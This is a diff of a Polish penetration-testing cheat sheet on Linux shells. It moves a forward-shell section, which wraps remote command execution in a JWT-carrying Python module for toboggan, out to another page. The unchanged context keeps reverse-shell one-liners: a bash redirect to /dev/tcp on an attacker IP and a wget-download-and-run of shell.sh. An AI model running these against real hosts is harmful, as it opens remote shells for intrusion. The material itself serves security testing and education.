@@ -55,55 +55,7 @@ echo -e '#!/bin/bash\nbash -i >& /dev/tcp/1<ATTACKER-IP>/<PORT> 0>&1' > /tmp/sh.
 wget http://<IP attacker>/shell.sh -P /tmp; chmod +x /tmp/shell.sh; /tmp/shell.sh
 ```
 
-## <span class="translation-source-anchor" id="forward-shell"></span>Powłoka przekazująca
-
-Gdy dostępne jest RCE, ale zaporę, NAT lub filtrowanie ruchu wychodzącego blokuje powłokę zwrotną, powłoka przekazująca przez kanał RCE może zapewnić sesję o ograniczonej interaktywności.<sup>[[12]](#references)</sup>
-
-Polecanym narzędziem do tego celu jest [toboggan](https://github.com/n3rada/toboggan.git), które opakowuje mechanizm wykonywania poleceń w interaktywną sesję.<sup>[[12]](#references)</sup>
-
-Aby użyć toboggan, utwórz moduł Pythona dostosowany do kontekstu RCE systemu docelowego; interfejs modułu wymaga funkcji `execute(command, timeout)`, która zwraca wynik polecenia.<sup>[[12]](#references)</sup> Na przykład moduł o nazwie `nix.py` mógłby mieć następującą strukturę:
-
-```python3
-import jwt
-import httpx
-
-def execute(command: str, timeout: float = None) -> str:
-    # Generate JWT Token embedding the command, using space-to-${IFS} substitution for command execution
-    token = jwt.encode(
-        {"cmd": command.replace(" ", "${IFS}")}, "!rLsQaHs#*&L7%F24zEUnWZ8AeMu7^", algorithm="HS256"
-    )
-
-    response = httpx.get(
-        url="https://vulnerable.io:3200",
-        headers={"Authorization": f"Bearer {token}"},
-        timeout=timeout,
-        # ||BURP||
-        verify=False,
-    )
-
-    # Check if the request was successful
-    response.raise_for_status()
-
-    return response.text
-```
-
-Uruchom moduł za pomocą aktualnej składni wiersza poleceń toboggan:<sup>[[12]](#references)</sup>
-
-```shell
-toboggan nix.py
-```
-
-Spowoduje to uruchomienie sesji interaktywnej. W przypadku wbudowanego backendu Burp Suite użyj `toboggan --request burp_request.xml`; w przypadku backendu opakowującego polecenie użyj `toboggan --exec-wrapper '<command_template>'`.<sup>[[12]](#references)</sup>
-
-Inną możliwością jest implementacja powłoki przekazującej `IppSec` [**https://github.com/IppSec/forward-shell**](https://github.com/IppSec/forward-shell).<sup>[[13]](#references)</sup>
-
-Musisz zmodyfikować następujące elementy:<sup>[[13]](#references)</sup>
-
-- Adres URL podatnego hosta
-- Prefiks i sufiks ładunku (jeśli występują)
-- Sposób wysłania ładunku (nagłówki? dane? dodatkowe informacje?)
-
-Następnie możesz **wysyłać polecenia** lub użyć **polecenia `upgrade`** , aby uzyskać pełny PTY; implementacja odpytuje o wynik w przybliżeniu co 1,3 sekundy.<sup>[[13]](#references)</sup>
+Gdy istniejący kanał RCE działa, ale zaporę sieciową, NAT lub filtrowanie ruchu wychodzącego blokują powłokę zwrotną, użyj zamiast niej [powłok forward przez kanał RCE](../forward-shells-over-rce.md).
 
 ## Netcat
 
@@ -495,8 +447,6 @@ Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new
 - [9] [explainshell.com](https://explainshell.com/)
 - [10] [Podręcznik Bash: przekierowania](https://www.gnu.org/s/bash/manual/html_node/Redirections.html)
 - [11] [Podręcznik Bash: uruchamianie Bash](https://www.gnu.org/software/bash/manual/html_node/Invoking-Bash.html)
-- [12] [toboggan](https://github.com/n3rada/toboggan)
-- [13] [forward-shell](https://github.com/IppSec/forward-shell)
 - [14] [Instrukcje wdrażania Global Socket](https://www.gsocket.io/deploy/)
 - [15] [openssl-req](https://docs.openssl.org/4.0/man1/openssl-req/)
 - [16] [openssl-s_server](https://docs.openssl.org/master/man1/openssl-s_server/)
